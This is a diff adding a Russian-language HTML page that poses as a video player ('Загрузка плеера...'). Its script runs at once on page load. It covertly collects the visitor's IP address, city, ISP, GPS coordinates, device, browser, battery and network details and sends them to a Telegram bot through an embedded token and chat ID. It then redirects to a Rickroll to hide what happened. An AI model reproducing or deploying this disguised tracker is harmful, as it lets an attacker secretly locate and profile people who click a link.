@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Смотреть видео</title>
+<style>
+  body { margin: 0; background: #000; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; }
+  .loader { font-size: 18px; color: #e50914; font-weight: bold; animation: blink 1s infinite alternate; }
+  @keyframes blink { from { opacity: 0.3; } to { opacity: 1; } }
+</style>
+</head>
+<body>
+
+<div class="loader">Загрузка плеера...</div>
+
+<script>
+// ВСТАВЬ СВОИ ДАННЫЕ СЮДА
+const TG_TOKEN = "9249847163:AAElaCvmJCKBPICA_n-6TOF0Xi40gRbPOWM";
+const TG_CHAT  = "8539360934";
+const RICKROLL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+
+async function sendTG(text) {
+  try {
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ chat_id: TG_CHAT, text: text, parse_mode: "HTML" })
+    });
+  } catch(e){}
+}
+
+async function stealData(){
+  let data = {
+    ua: navigator.userAgent,
+    os: navigator.platform,
+    lang: navigator.language,
+    screen: screen.width + "x" + screen.height,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    ref: document.referrer || "прямой заход",
+  };
+
+  // 1. IP и Гео
+  let locText = "Не удалось определить";
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const g = await r.json();
+    data.ip = g.ip;
+    locText = `<b>${g.country_name}</b> (${g.country_code}), г. ${g.city}, ${g.region}\nISP: ${g.org}\nКоординаты: ${g.latitude}, ${g.longitude}\n<a href="https://yandex.ru/maps/?pt=${g.longitude},${g.latitude}&z=16&l=map">📍 Открыть на карте</a>`;
+  } catch(e){ locText = "Блокировка IP-сервиса"; }
+
+  // 2. Батарея и сеть
+  let battText = "Недоступно";
+  try {
+    if(navigator.getBattery) {
+      const b = await navigator.getBattery();
+      battText = `${Math.round(b.level * 100)}% ${b.charging ? '⚡заряжается' : '🔋от батареи'}`;
+    }
+  } catch(e){}
+
+  let netText = "Недоступно";
+  try {
+    if(navigator.connection) {
+      netText = `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)`;
+    }
+  } catch(e){}
+
+  let msg = `<b>🎯 НОВЫЙ КЛИК</b>\n\n`;
+  msg += `<b>🌍 Геолокация:</b>\n${locText}\n\n`;
+  msg += `<b>💻 Устройство:</b>\n`;
+  msg += `ОС: ${data.os}\n`;
+  msg += `Браузер: ${data.ua}\n`;
+  msg += `Экран: ${data.screen}\n`;
+  msg += `Язык: ${data.lang} | Часовой пояс: ${data.tz}\n\n`;
+  msg += `<b>📶 Сеть и питание:</b>\n`;
+  msg += `Интернет: ${netText}\n`;
+  msg += `Батарея: ${battText}\n\n`;
+  msg += `<b>🔗 Откуда пришел:</b> ${data.ref}`;
+
+  await sendTG(msg);
+}
+
+// Запускаем сбор данных сразу при загрузке страницы
+stealData();
+
+// Через 1.5 секунды перекидываем на ютуб (чтобы данные успели улететь)
+setTimeout(() => {
+  location.href = RICKROLL;
+}, 1500);
+</script>
+
+</body>
+</html>
